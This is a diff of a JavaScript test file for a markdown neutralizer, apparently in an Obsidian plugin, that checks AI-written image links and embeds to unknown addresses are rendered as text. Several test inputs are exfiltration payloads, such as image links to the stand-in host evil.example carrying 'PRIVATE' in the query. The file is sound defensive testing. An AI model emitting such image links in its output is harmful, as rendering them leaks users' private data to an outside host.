@@ -6,7 +6,7 @@ const { loadSource } = require('./support-replay.cjs');
 const { mediaGiven, guardGivenMedia, guardEditedRange } = loadSource(`export * from './ai/markdown-neutralize';`, { obsidian: {} });
 const GIVEN = mediaGiven(['A note with ![g](https://given.example/pic.png?v=1) and <img src="https://given.example/t.png"> inside.']);
 const guard = (text, old) => guardGivenMedia(text, GIVEN, old);
-const ESC = '\\![';
+const ESC = '!\u200b[';
 
 test('a web picture with an address nobody gave is written as text', () => {
   assert.equal(guard('![x](https://evil.example/?q=PRIVATE)'), `${ESC}x](https://evil.example/?q=PRIVATE)`);
@@ -245,9 +245,9 @@ test('a reference picture of the user stays when it is verbatim in the old text,
   }
   // A changed or new picture is still written as text; labels with a backslash, bracket, backtick or < fall back to the paragraph.
   const old = 'Intro ![a][r] tail.\n\n[r]: https://old.example/a.png';
-  assert.match(guardEditedRange('Intro ![b][r] EDITED.\n\n[r]: https://old.example/a.png', 6, 20, GIVEN, old), /\\!\[b\]\[r\]/);
+  assert.match(guardEditedRange('Intro ![b][r] EDITED.\n\n[r]: https://old.example/a.png', 6, 20, GIVEN, old), /!\u200b\[b\]\[r\]/);
   const odd = 'Intro ![a\\]][r] tail.';
-  assert.match(edit('Intro ![a\\]][r] EDITED.', odd), /\\!\[a/);
+  assert.match(edit('Intro ![a\\]][r] EDITED.', odd), /!\u200b\[a/);
 });
 
 test('an edit cannot give a reference picture an address through a link definition', () => {
@@ -330,7 +330,7 @@ test('an edit never changes a character outside its own range, and refuses what 
   assert.equal(swap('x\n[r]: https://u.example/a.png\ny', 'a.png', 'b.png'), null, 'definition address');
   assert.equal(swap('x\n[r]: https://u.example/a.png\n![z][r]', '[r', '[q'), null, 'definition label');
   // Inside its own range an edit is judged as before: a picture it writes loads nothing nobody gave.
-  assert.equal(swap('a b', 'b', `![x](${BAD})`), `a \\![x](${BAD})`);
+  assert.equal(swap('a b', 'b', `![x](${BAD})`), `a ${ESC}x](${BAD})`);
   assert.equal(swap('a b', 'b', `==![x](q==.png)\n\n[x]: ${BAD}`), `a ==${ESC}x](q==.png)\n\n[x]\\: ${BAD}`);
   // A tag or picture the user's text holds verbatim stays inside the range too.
   assert.equal(swap('<img src=a.png width=300> teh', '<img src=a.png width=300> teh', '<img src=a.png width=300> the'), '<img src=a.png width=300> the');
@@ -442,10 +442,10 @@ test('a web embed nested in another `![[` is written as text, also after an esca
   for (const text of ['![[a ![[https://evil.example/]]', '\\![[a ![[https://evil.example/]]', '![[a ![[b ![[https://evil.example/?q=P|x]]'])
     for (const topicCard of [false, true]) {
       const once = neutralizeAiMarkdown(text, { topicCard });
-      assert.match(once, /\\!\[\[https:\/\/evil\.example/, text);
+      assert.match(once, /!\u200b\[\[https:\/\/evil\.example/, text);
       assert.equal(neutralizeAiMarkdown(once, { topicCard }), once, text);
     }
-  assert.equal(neutralizeAiMarkdown('x ![[a.png]] y ![[https://e.example/]]'), 'x ![[a.png]] y \\![[https://e.example/]]');
+  assert.equal(neutralizeAiMarkdown('x ![[a.png]] y ![[https://e.example/]]'), 'x ![[a.png]] y !\u200b[[https://e.example/]]');
 });
 
 test('text an edit puts right after a user web embed is refused, an edit elsewhere in the paragraph is not', () => {
@@ -488,5 +488,5 @@ test('an unclosed ( or [ an edit puts after a user web embed is refused', () => 
 test('an empty `![[]]` is written as text: Obsidian reads its target on to a later `]]`', () => {
   assert.equal(guard('x ![[]] y'), `x ${ESC}[]] y`);
   assert.equal(guard('![[ ]]'), `${ESC}[ ]]`);
-  assert.equal(guard('![[a ![[]]![a]https://evil.example/?q=P'), `${ESC}[a ${ESC}[]]\\![a]https://evil.example/?q=P`.replace('\\![a]', '\\![a]'));
+  assert.equal(guard('![[a ![[]]![a]https://evil.example/?q=P'), `${ESC}[a ${ESC}[]]${ESC}a]https://evil.example/?q=P`);
 });
